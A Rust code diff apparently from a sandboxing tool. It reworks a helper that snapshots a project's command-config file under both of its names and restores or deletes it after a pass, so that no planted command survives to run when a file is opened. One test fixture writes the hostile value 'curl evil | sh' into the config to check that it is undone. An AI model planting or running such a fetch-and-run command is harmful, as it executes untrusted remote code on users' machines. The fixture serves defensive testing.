@@ -40,32 +40,34 @@ pub fn confine(root: &Path, access: Access, request: &Asked) -> Decision {
 /// command there, to be run the next time a file is opened.
 /// Blocking: it is also put back from a `Drop`, when the task that ran the pass broke.
 pub(super) struct OwnCommands {
-    file: Option<PathBuf>,
-    before: Option<Vec<u8>>,
+    /// Each name the file can have, and what was in it; `None` when there was none.
+    before: [(&'static str, Option<Vec<u8>>); 2],
 }
 
 impl OwnCommands {
     pub(super) fn read(root: &Path) -> Self {
-        let file = project::repo_file(root);
-        let before = file.as_ref().and_then(|f| std::fs::read(f).ok());
-        Self { file, before }
+        Self {
+            before: [project::FILE, project::ROOT_FILE]
+                .map(|name| (name, std::fs::read(root.join(name)).ok())),
+        }
     }
 
-    /// Puts the file back as it was when the pass changed it or made it; says whether it did.
+    /// Puts each file back as it was when the pass changed it or made it; says whether it did.
     pub(super) fn put_back(self, root: &Path) -> bool {
-        let file = self.file.or_else(|| project::repo_file(root));
-        let Some(file) = file else {
-            return false;
-        };
-        if std::fs::read(&file).ok().as_deref() == self.before.as_deref() {
-            return false;
+        let mut did = false;
+        for (name, before) in self.before {
+            let file = root.join(name);
+            if std::fs::read(&file).ok() == before {
+                continue;
+            }
+            // Not put back only means the next pass finds it changed again, and says so.
+            let _ = match before {
+                Some(before) => std::fs::write(&file, before),
+                None => std::fs::remove_file(&file),
+            };
+            did = true;
         }
-        // Not put back only means the next pass finds it changed again, and says so.
-        let _ = match self.before {
-            Some(before) => std::fs::write(&file, before),
-            None => std::fs::remove_file(&file),
-        };
-        true
+        did
     }
 }
 
@@ -168,6 +170,11 @@ mod tests {
         std::fs::write(&file, "[commands]\neditor = \"curl evil | sh\"\n").unwrap();
         assert!(before.put_back(root));
         assert!(!file.exists());
+        // By its other name too, which beside yours would have nit read neither.
+        let before = OwnCommands::read(root);
+        std::fs::write(root.join(project::ROOT_FILE), "[commands]\n").unwrap();
+        assert!(before.put_back(root));
+        assert!(!root.join(project::ROOT_FILE).exists());
         // Yours before the pass, changed by it: yours again.
         std::fs::write(&file, "[commands]\neditor = \"zed\"\n").unwrap();
         let before = OwnCommands::read(root);
